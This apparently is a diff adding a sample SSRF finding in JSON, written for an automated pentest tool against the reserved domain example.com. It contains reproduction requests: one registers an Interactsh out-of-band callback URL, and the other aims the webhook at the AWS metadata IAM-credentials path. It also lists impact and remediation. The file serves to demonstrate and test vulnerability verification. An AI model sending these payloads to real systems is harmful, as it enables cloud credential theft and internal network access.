@@ -1,0 +1,76 @@
+{
+  "id": "FIND-002",
+  "title": "SSRF in /api/v1/webhook/register - Internal metadata service reachable",
+  "severity": "critical",
+  "type": "ssrf",
+  "status": "confirmed",
+  "tested_at": "2026-04-19",
+  "cvss_estimate": "9.1 (Critical)",
+  "target": {
+    "host": "api.example.com",
+    "endpoint": "/api/v1/webhook/register",
+    "method": "POST",
+    "program": "Sample Bug Bounty (架空)"
+  },
+  "hypothesis_id": "HYP-002",
+  "oracle_result": {
+    "verdict": "confirmed",
+    "vuln_type": "ssrf",
+    "matched_signals": [
+      {
+        "id": "signal-a",
+        "category": "required",
+        "value": true,
+        "evidence": "interactsh callback received in 1.8s from target source IP 192.0.2.42; required_token nzssrf93x matched"
+      },
+      {
+        "id": "signal-b",
+        "category": "required_alt",
+        "value": true,
+        "evidence": "metadata_probe body matched /^(ami-id|instance-id|iam/|user-data)/ — AWS IMDSv1 reachable"
+      }
+    ],
+    "false_positive_guards_passed": true,
+    "evaluated_at": "2026-04-19T01:12:00Z",
+    "refinement_iterations": 0,
+    "tier_confirmed_at": 1
+  },
+  "reproduction": {
+    "setup": [
+      "Start fresh Interactsh session: interactsh-client -v",
+      "Capture OOB hostname (e.g. {OOB_SESSION}.oast.fun) and canary token nzssrf93x"
+    ],
+    "requests": [
+      {
+        "step": 1,
+        "description": "Baseline: register a legitimate webhook URL",
+        "method": "POST",
+        "url": "/api/v1/webhook/register",
+        "headers": {"Authorization": "Bearer {ATTACKER_TOKEN}", "Content-Type": "application/json"},
+        "body": {"url": "https://webhook.site/baseline-{NORMAL_TOKEN}"},
+        "expected": "201 Created + no callback at attacker-controlled domain"
+      },
+      {
+        "step": 2,
+        "description": "Exploit: register an OOB URL — confirms the server fetches the URL",
+        "method": "POST",
+        "url": "/api/v1/webhook/register",
+        "headers": {"Authorization": "Bearer {ATTACKER_TOKEN}", "Content-Type": "application/json"},
+        "body": {"url": "https://{OOB_SESSION}.oast.fun/probe-nzssrf93x"},
+        "expected": "Interactsh callback within 60s; source IP matches target egress (192.0.2.42)"
+      },
+      {
+        "step": 3,
+        "description": "Escalation: pivot to AWS IMDS",
+        "method": "POST",
+        "url": "/api/v1/webhook/register",
+        "headers": {"Authorization": "Bearer {ATTACKER_TOKEN}", "Content-Type": "application/json"},
+        "body": {"url": "http://169.254.169.254/latest/meta-data/iam/security-credentials/"},
+        "expected": "Response body contains IAM role name reflected back via webhook delivery log"
+      }
+    ]
+  },
+  "impact": "Webhook URL parameter is fetched server-side without scheme/host restriction. Attacker can (1) port-scan internal RFC1918 ranges from the API server, (2) read AWS IMDSv1 metadata including temporary IAM credentials, (3) reach internal-only management endpoints. IMDSv2 is not enforced.",
+  "remediation": "Validate URLs against an allowlist of trusted destinations; reject any URL whose resolved IP is private (RFC 1918), link-local (169.254/16), loopback, or IPv6 ULA. Enforce IMDSv2 (HttpTokens=required) on the instance metadata service. Run the webhook fetch worker in a dedicated egress-restricted VPC subnet.",
+  "note": "This is a SAMPLE finding for example.com (RFC 2606 reserved domain) demonstrating the ssrf_oracle's OOB-based verdict. Not a real vulnerability report. The `nzssrf93x` canary is illustrative; pt-poc generates unique tokens per run."
+}
